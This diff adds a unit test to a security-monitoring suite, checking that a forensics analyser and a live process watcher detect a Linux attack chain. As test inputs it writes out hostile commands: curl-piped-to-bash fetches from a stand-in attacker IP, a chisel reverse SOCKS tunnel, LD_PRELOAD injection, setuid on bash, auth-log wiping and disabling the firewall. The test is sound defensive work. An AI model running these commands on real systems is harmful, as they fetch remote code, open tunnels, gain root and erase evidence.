@@ -312,6 +312,35 @@ class TestGuardianSoc(unittest.TestCase):
         self.assertIn("T1190", {s["mitre_id"] for s in pa5["intent_steps"]})
         self.assertTrue(any(i["ip"] == "84.200.89.62" for i in pa5["ips"]))
 
+    def test_linux_native_brace_process_sub_tunneling_logwipe_and_persistence(self) -> None:
+        import security_watcher as sw
+
+        # 1. Bash brace expansion + process substitution + log wipe + LD_PRELOAD + chisel tunnel
+        lin_chain = (
+            "{curl,-fsSL,http://203.0.113.44/init.sh} | bash; "
+            "bash <(curl -s http://203.0.113.44/stage2.sh); "
+            "chisel client 203.0.113.44:8000 R:socks; "
+            "echo /tmp/evil.so >> /etc/ld.so.preload; "
+            "chmod u+s /bin/bash; > /var/log/auth.log; ufw disable"
+        )
+        pa = soc_engine.analyze_payload_forensics(lin_chain, store=None, allow_geo_network=False)
+        self.assertIn("Bash brace expansion ({a,b})", pa["decoding_layers"])
+        self.assertTrue(any(u["filename"] == "init.sh" for u in pa["urls"]))
+        mitres = {s["mitre_id"] for s in pa["intent_steps"]}
+        for mid in ("T1105", "T1620", "T1572", "T1070", "T1562.001", "T1543"):
+            self.assertIn(mid, mitres, f"Expected Linux MITRE {mid}")
+
+        # 2. Live watcher auto-kills bash <(curl ...), ufw disable, log wipe, and chisel
+        for cmd in (
+            "bash <(curl -fsSL http://203.0.113.44/p.sh)",
+            "ufw disable",
+            "truncate -s 0 /var/log/auth.log",
+            "chisel client 203.0.113.44:9000 R:socks",
+        ):
+            f = sw.classify_process({"pid": "701", "ppid": "1", "user": "www-data", "comm": "sh", "args": cmd, "exe": "/bin/sh"}, {})
+            self.assertIsNotNone(f, f"Expected live detection for Linux cmd: {cmd}")
+            self.assertTrue(f["auto_kill"])
+
 
 if __name__ == "__main__":
     unittest.main()
